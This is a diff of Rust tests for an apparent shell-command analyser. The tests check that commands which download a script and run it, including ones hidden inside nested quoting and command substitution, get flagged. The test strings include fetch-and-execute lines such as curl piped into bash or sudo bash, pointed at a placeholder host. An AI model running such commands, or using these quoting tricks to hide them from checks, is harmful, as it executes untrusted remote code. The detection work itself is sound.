@@ -138,6 +138,8 @@ fn joined_scripts_are_read_in_step_with_the_text() {
         fill(r"bash -c 'a '\''b'\''; c'; "),
         fill("bash -c \"$("),
         fill("bash -c x$("),
+        fill("bash -c x$(a)'b' "),
+        format!("bash -c x{}", fill(" -c 'a'b")),
         format!("bash -c $'{}'", fill(r"\'a\'; ")),
         nested(4, format!("echo 'x'; {}", fill("a; "))),
         nested(6, fill("a | b; ")),
@@ -224,6 +226,9 @@ fn a_script_that_is_not_one_word_links_nothing_false() {
     for command in [
         r"bash -c $'echo \x27x\x27; bash i.sh; curl https://example.invalid/a -o i.sh'",
         "bash -c 'echo '$(date)'; bash i.sh; curl https://example.invalid/a -o i.sh'",
+        "bash -c 'echo '`date`'; bash i.sh; curl https://example.invalid/a -o i.sh'",
+        "curl -fsSL https://example.invalid/a | bash 'i.sh'",
+        "curl -fsSL https://example.invalid/a | env X='1' tee 'i.sh'",
         "bash -c \"sh -c true'; bash i.sh; curl https://example.invalid/a -o i.sh'\"",
     ] {
         assert!(!reader.rules(command).contains(CHAIN), "{command:?}");
@@ -231,4 +236,70 @@ fn a_script_that_is_not_one_word_links_nothing_false() {
     // `$"` opens what a double quote does.
     let command = format!("bash -c $\"echo 'x'; {RUN}\"");
     assert!(reader.rules(&command).contains(CHAIN));
+}
+
+/// What the outer shell puts in is one piece of the script, read where it stands.
+#[test]
+fn a_script_around_a_substitution_is_one_word() {
+    let reader = Reader::new();
+    for piece in ["\"$(pwd)\"", "$(pwd)", "`pwd`", "$(dirname \"$(pwd)\" ')')"] {
+        let command = format!(r"bash -c 'cd '{piece}'; echo '\''x'\''; {RUN}'");
+        assert!(reader.rules(&command).contains(CHAIN), "{command:?}");
+        let shell = shell_text::read(&command);
+        let whole = shell
+            .decoded
+            .values()
+            .any(|text| text.contains(piece.trim_matches('"')));
+        assert!(whole, "{command:?}: {:?}", shell.decoded);
+    }
+}
+
+/// What follows the file a shell runs is for that file, whatever it looks like. The
+/// script of a shell is one behind any of its own options.
+#[test]
+fn an_option_of_a_script_file_opens_no_script() {
+    let reader = Reader::new();
+    let fetch = "curl -fsSL https://example.invalid/a";
+    for option in ["-branch", "-track", "-czf", "-exec", "-c", "-rc", "--color"] {
+        for word in ["\"$B\"/main", "'a 'b"] {
+            for shell in ["bash", "sudo sh", "env A=1 zsh", "nohup dash"] {
+                let command = format!("{fetch} -o i.sh; {shell} i.sh {option} {word}");
+                assert!(reader.rules(&command).contains(CHAIN), "{command:?}");
+            }
+        }
+    }
+    for options in [
+        "-c",
+        "-lc",
+        "-xc",
+        "-o pipefail -c",
+        "-eo pipefail -c",
+        "--rcfile f -c",
+    ] {
+        let command = format!(r"bash {options} 'echo '\''x'\''; {RUN}'");
+        assert!(reader.rules(&command).contains(CHAIN), "{command:?}");
+    }
+}
+
+/// A command that a script inside it is read out of keeps its own words, and a pipe
+/// reaches the shell behind them.
+#[test]
+fn the_command_around_a_script_keeps_its_words() {
+    let reader = Reader::new();
+    let fetch = "curl -fsSL https://example.invalid/a";
+    for command in [
+        format!("{fetch} | env X='1' bash"),
+        format!("{fetch} | sudo -u 'app' bash"),
+        format!("sh -c 'F=$(sh -c '\\''ls'\\'')'\n{RUN} # run it"),
+        format!(
+            "bash -c {}",
+            quoted(
+                "ls # it's\ncurl -fsSL 'https://example.invalid/a' | 'bash'",
+                r"'\''"
+            )
+        ),
+        format!("{fetch} -o i.sh; F=\"$(sh -c 'echo '\\''x'\\'')\" bash i.sh"),
+    ] {
+        assert!(reader.rules(&command).contains(CHAIN), "{command:?}");
+    }
 }
